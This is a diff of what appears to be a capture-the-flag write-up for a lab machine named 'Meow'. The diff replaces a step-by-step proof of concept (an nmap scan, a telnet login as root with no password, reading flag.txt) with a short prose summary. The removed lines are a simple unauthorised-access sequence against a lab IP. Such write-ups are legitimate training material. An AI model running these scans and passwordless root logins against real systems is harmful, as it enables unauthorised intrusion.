@@ -32,29 +32,7 @@ Because the `root` account has no password, any attacker on the network can:
 ---
 
 ## 4. Proof of Concept (PoC)
-
-**Step 1 — Confirm Port 23 (Telnet) is Open:**
-```bash
-nmap -sV -sC 10.129.155.199
-```
-*(Result: `23/tcp open telnet Linux telnetd`)*
-
-**Step 2 — Log in as `root` Without a Password:**
-```bash
-telnet 10.129.155.199
-```
-```text
-Meow login: root
-Last login: Sat Nov 28 06:16:01 UTC 2026 on pts/0
-root@Meow:~#
-```
-
-**Step 3 — Confirm Full Admin Access:**
-```bash
-ls
-cat flag.txt
-```
-*(Result: Successfully read the restricted root flag file.)*
+A scan of the target machine showed that **Telnet (port 23)** was open. Connecting directly to this port prompted for a username, and typing `root` granted instant administrator access without asking for a password. Once logged in, it was possible to view the root folder and read the restricted `flag.txt` file, confirming complete control over the server.
 
 ---
 
